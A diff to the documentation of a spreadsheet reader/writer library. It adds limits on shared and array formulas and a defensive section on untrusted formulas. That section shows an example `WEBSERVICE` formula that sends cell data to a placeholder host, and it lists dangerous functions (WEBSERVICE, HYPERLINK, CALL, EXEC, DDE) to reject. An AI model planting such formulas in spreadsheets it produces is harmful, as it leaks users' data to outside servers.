@@ -435,7 +435,9 @@ Rules:
 
 - A shared formula is one master cell and many cells that use its text. The reader moves each relative reference to the row and column of the cell. A reference with `$` does not move. Text in quotes and the name in `INDIRECT("A1")` are text, so they do not move. This is the same as Excel.
 - The reader keeps the master of each shared formula until its last row, so memory stays flat. It keeps 65,536 masters and 32 MiB of formula data at most.
-- A formula has 8,192 characters at most in `.xlsx` and 32,768 characters in SpreadsheetML (R1C1 text). The formula text counts against `maxTextChars` and against the text limit of one row.
+- A formula has 8,192 characters at most in `.xlsx` and 32,768 characters in SpreadsheetML (R1C1 text). This also applies to the text of a shared dependant after the shift, because the writer cannot write a longer formula and Excel cannot open one. The formula text counts against `maxTextChars` and against the text limit of one row.
+- The reader gives the rows to you in blocks. A block ends at 1,048,576 cells or at 4,194,304 characters of text, whichever comes first, so shared formulas that expand to long text cannot fill the memory. A row is never split. One row can hold 33,554,432 characters of text at most.
+- An array range must be a cell or a range such as `C2:C4`, with the formula in its top left cell. It must have 1,048,576 cells at most. A range cannot overlap another array range. A formula cannot be inside the range of another array formula. A file that breaks one of these rules causes `BAD_VALUE`, because Excel repairs such a file.
 - A shared formula without a master before it, a bad `ref`, and a bad array range cause `BAD_VALUE`. Past a limit, the reader throws `LIMIT`. The error is an `XlsxReadError`. See [Errors](#errors).
 - `readObjects` uses the result of a formula cell in the header row as the key.
 - The speed does not change without the option. With the option, 1,000,000 rows of 5 formula cells read in about 8 seconds with 81 MB of memory. With shared formulas it takes about 7.4 seconds with 112 MB.
@@ -465,9 +467,15 @@ await writer.end()
 ```
 
 - The writer writes each shared formula as a plain formula in each cell.
-- An array formula needs `array`. The writer writes `t="array"` and the range on the cell. The range is a cell or a range such as `C2:C4`. It must be in the sheet and have 1,048,576 cells at most. It must contain the cell of the formula. Write the other cells of the range yourself. A bad range throws an `Error`.
+- An array formula needs `array`. The writer writes `t="array"` and the range on the cell. The range is a cell or a range such as `C2:C4`. It must be in the sheet and have 1,048,576 cells at most. The formula must be in the top left cell of the range. Write the other cells of the range yourself, with plain values only. The writer refuses a range that overlaps an open array range, and a formula inside an open array range. It keeps one number for each column (64 KiB at most) to check this. A bad range throws an `Error`.
 - A cell cannot have a `FormulaValue` and a `formula`. Use one of them.
 - A formula that you write has 8,192 characters at most.
+
+#### Formulas from a file you do not trust
+
+A formula that you read from a file and write again is a live formula. Excel runs it when a user opens the new file. A formula such as `WEBSERVICE("https://example.com/?"&A1)` or `HYPERLINK(...)` can send data to a server or open a link. The reader never runs a formula, but the new file can.
+
+Before you write formulas from a file you do not trust, check each one. Read the file with `formulas: true` and look at `value.formula`. Reject or remove the cell when the text has a function that you do not allow, for example `WEBSERVICE`, `HYPERLINK`, `CALL`, `REGISTER`, `EXEC` or `DDE`, or an external reference such as `[1]Sheet1!A1` or `'C:\\`. Write `value.result` as a plain value instead of the `FormulaValue` to keep the result and drop the formula. The conversions (`xlsxToCsv`, `xlsxToJson`, `xlsToXlsx`) never read formulas, so they are safe for this.
 
 #### Conversions keep the results
 
